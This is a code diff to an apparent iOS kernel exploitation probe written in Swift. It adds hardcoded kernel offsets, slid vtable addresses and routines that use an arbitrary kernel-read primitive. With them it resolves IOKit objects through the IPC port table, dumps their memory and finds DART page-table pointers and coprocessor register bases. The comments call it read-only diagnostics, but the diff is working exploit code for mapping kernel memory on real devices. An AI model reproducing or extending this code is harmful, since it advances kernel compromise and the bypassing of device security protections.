@@ -103,6 +103,12 @@ final class AGXUATProbe {
         static let entryIeBits: UInt64     = 0x08
         static let entryIeNext: UInt64     = 0x0c
         static let portKobject: UInt64     = 0x50
+        // Category-2 object fields (session-2 static map).
+        static let ascRegsOff: UInt64      = 0x100   // AppleA7IOP::start stores reg[0] base
+        static let dartNinstOff: UInt64    = 0x9b4   // instance count
+        static let dartArrOff: UInt64      = 0xc98   // instance array
+        static let dartInstStride: UInt64  = 0x20
+        static let dartInstPTOff: UInt64   = 0x10    // page-table KVA
         /// zalloc/SMR tag bit used by is_table (bit 38 on this build).
         static let taggedTableBit: UInt64  = 0x0000_0040_0000_0000
         static let maxEntryIndex: UInt64   = 0x2_0000
@@ -1706,6 +1712,76 @@ final class AGXUATProbe {
         return kobj
     }
 
+    private func safeWords(_ addr: UInt64, _ len: Int, label: String) {
+        var out = ""
+        var o = 0
+        while o < len {
+            let a = addr &+ UInt64(o)
+            guard ds_isvalid(a), let q = safeKread(a) else {
+                out += " <invalid>"
+                break
+            }
+            out += String(format: " %llx", q)
+            o += 8
+        }
+        emit("\(label):\(out)")
+    }
+
+    /// Read a NUL-terminated ASCII string one guarded qword at a time.
+    /// Returns nil unless the first byte is printable, so random data does not
+    /// produce a string.
+    private func readCString(_ addr: UInt64, max: Int) -> String? {
+        var bytes: [UInt8] = []
+        var o = 0
+        var first = true
+        while o < max {
+            guard ds_isvalid(addr &+ UInt64(o)),
+                  let q = safeKread(addr &+ UInt64(o)) else { return nil }
+            for i in 0..<8 {
+                let b = UInt8((q >> (8 * i)) & 0xff)
+                if first {
+                    guard b >= 0x20, b <= 0x7e else { return nil }
+                    first = false
+                }
+                if b == 0 {
+                    return String(bytes: bytes, encoding: .utf8)
+                }
+                bytes.append(b)
+                if bytes.count >= max {
+                    return String(bytes: bytes, encoding: .utf8)
+                }
+            }
+            o += 8
+        }
+        return String(bytes: bytes, encoding: .utf8)
+    }
+
+    /// Category 2, C2.1: print the object window and look for the concrete
+    /// class name. A qword is only followed after xpaci + range + alignment
+    /// checks, and the string must start with printable ASCII.
+    private func inspectKobject(_ kobj: UInt64, label: String) -> UInt64 {
+        guard kobj != 0, ds_isvalid(kobj), plausibleHeapVA(kobj) else {
+            emit("OBJ \(label): no kobject")
+            return 0
+        }
+        safeWords(kobj, 0x60, label: "OBJ \(label)")
+        let names = ["AppleSmartIO", "AppleT8110DART", "AppleASCWrapV6",
+                     "AppleA7IOP", "AppleARMIODevice", "IOService"]
+        var off: UInt64 = 0
+        while off < 0x60 {
+            let v = ds_kreadptr(kobj &+ off)
+            if v != 0, ds_isvalid(v), plausibleKernelVA(v), (v & 7) == 0,
+               let s = readCString(v, max: 48), !s.isEmpty {
+                let hit = names.first { s.contains($0) }
+                emit(String(format: "CN %@: +0x%llx -> 0x%llx \"%@\"%@",
+                            label, off, v, s,
+                            hit != nil ? " MATCH:\(hit!)" : ""))
+            }
+            off += 8
+        }
+        return kobj
+    }
+
     private func ipcPortDiagnose() {
         emit("IPC DIAG: read-only, no autda")
         guard loadIOKit() else { emit("IPC DIAG: no IOKit"); return }
@@ -1757,6 +1833,10 @@ final class AGXUATProbe {
 
         var smartPort: UInt64 = 0
         var dartPort: UInt64 = 0
+        var smartKobj: UInt64 = 0
+        var dartKobj: UInt64 = 0
+        var ascKobj: UInt64 = 0
+        var sioSvc: UInt32 = 0
 
         if let m = "AppleSmartIO".withCString({ ioServiceMatching?($0) }),
            let getServices = ioServiceGetMatchingServices {
@@ -1773,10 +1853,12 @@ final class AGXUATProbe {
                        let p = ipcPortLookup(svc, table: table.base,
                                              size: table.size, label: "SmartIO") {
                         smartPort = p
-                        _ = ipcPortInspect(p, label: "SmartIO",
-                                           expectedVTable: 0xffff_fff0_07d5_92d0 &+ slide)
+                        sioSvc = svc          // keep alive: stop name reuse
+                        smartKobj = ipcPortInspect(p, label: "SmartIO",
+                                                   expectedVTable: 0xffff_fff0_07d5_92d0 &+ slide)
+                    } else {
+                        _ = ioObjectRelease?(svc)
                     }
-                    _ = ioObjectRelease?(svc)
                 }
                 _ = ioObjectRelease?(iter)
             }
@@ -1797,8 +1879,8 @@ final class AGXUATProbe {
                         if let p = ipcPortLookup(svc, table: table.base,
                                                  size: table.size, label: "DART") {
                             dartPort = p
-                            _ = ipcPortInspect(p, label: "DART",
-                                               expectedVTable: 0xffff_fff0_07d6_32d8 &+ slide)
+                            dartKobj = ipcPortInspect(p, label: "DART",
+                                                      expectedVTable: 0xffff_fff0_07d6_32d8 &+ slide)
                         }
                     }
                     _ = ioObjectRelease?(svc)
@@ -1814,11 +1896,86 @@ final class AGXUATProbe {
             if entry != 0 {
                 if let p = ipcPortLookup(entry, table: table.base,
                                          size: table.size, label: "ASC") {
-                    _ = ipcPortInspect(p, label: "ASC",
-                                       expectedVTable: 0xffff_fff0_07b3_2aa0 &+ slide)
+                    ascKobj = ipcPortInspect(p, label: "ASC",
+                                             expectedVTable: 0xffff_fff0_07b3_2aa0 &+ slide)
                 }
                 _ = ioObjectRelease?(entry)
             }
+        }
+
+        // === Category 2: bind the code rules to these objects (read-only) ===
+        emit("C2: begin object binding")
+        smartKobj = inspectKobject(smartKobj, label: "SmartIO")
+        dartKobj = inspectKobject(dartKobj, label: "DART")
+        ascKobj = inspectKobject(ascKobj, label: "ASC")
+
+        if smartKobj != 0 {
+            for off in [UInt64(0x90), 0x98, 0xa0, 0xa8, 0x838, 0x850] {
+                let raw = ds_kread64(smartKobj &+ off)
+                let ptr = ds_kreadptr(smartKobj &+ off)
+                emit(String(format: "SIO obj+0x%llx raw=0x%llx ptr=0x%llx",
+                            off, raw, ptr))
+            }
+        }
+
+        if ascKobj != 0 {
+            let regs = safeKread(ascKobj &+ IPC.ascRegsOff) ?? 0
+            emit(String(format: "ASCREG: kobj=0x%llx +0x100=0x%llx plausible=%@",
+                        ascKobj, regs, plausibleKernelVA(regs) ? "yes" : "no"))
+            if plausibleKernelVA(regs), (regs & 7) == 0 {
+                safeWords(regs, 0x20, label: "ASCREG first")
+                for off in [UInt64(0x1b46d), 0x1f46d] {
+                    let a = regs &+ off
+                    let aligned = a & ~UInt64(7)
+                    var bytes: [UInt8] = []
+                    var ok = true
+                    for k in 0..<5 {
+                        guard let q = safeKread(aligned &+ UInt64(k * 8)) else {
+                            ok = false
+                            break
+                        }
+                        for b in 0..<8 {
+                            bytes.append(UInt8((q >> (8 * b)) & 0xff))
+                        }
+                    }
+                    guard ok else {
+                        emit("SIG +0x\(String(off, radix: 16)) = <unreadable>")
+                        continue
+                    }
+                    let start = Int(a - aligned)
+                    let sig = Array(bytes[start..<min(start + 32, bytes.count)])
+                    let printable = sig.allSatisfy { $0 == 0 || (32...126).contains($0) }
+                    if printable, let s = String(bytes: sig, encoding: .utf8) {
+                        emit("SIG +0x\(String(off, radix: 16)) = \"\(s)\"")
+                    } else {
+                        emit("SIG +0x\(String(off, radix: 16)) = " +
+                             sig.map { String(format: "%02x", $0) }.joined())
+                    }
+                }
+            }
+        }
+
+        if dartKobj != 0 {
+            let ninst = safeKread32(dartKobj &+ IPC.dartNinstOff) ?? 0
+            let arrRaw = ds_kread64(dartKobj &+ IPC.dartArrOff)
+            let arr = ds_kreadptr(dartKobj &+ IPC.dartArrOff)
+            emit(String(format: "DART: ninst=0x%x arr_raw=0x%llx arr=0x%llx",
+                        ninst, arrRaw, arr))
+            if ninst > 0, ninst <= 32, plausibleHeapVA(arr) {
+                var i = 0
+                while i < Int(ninst), i < 8 {
+                    let base = arr &+ UInt64(i) &* IPC.dartInstStride
+                    let ptRaw = ds_kread64(base &+ IPC.dartInstPTOff)
+                    let pt = ds_kreadptr(base &+ IPC.dartInstPTOff)
+                    emit(String(format: "DART i%d pt_raw=0x%llx pt=0x%llx",
+                                i, ptRaw, pt))
+                    i += 1
+                }
+            }
+        }
+
+        if sioSvc != 0 {
+            _ = ioObjectRelease?(sioSvc)
         }
 
         emit(String(format: "IPC DIAG: SmartIO=0x%llx DART=0x%llx same=%@",
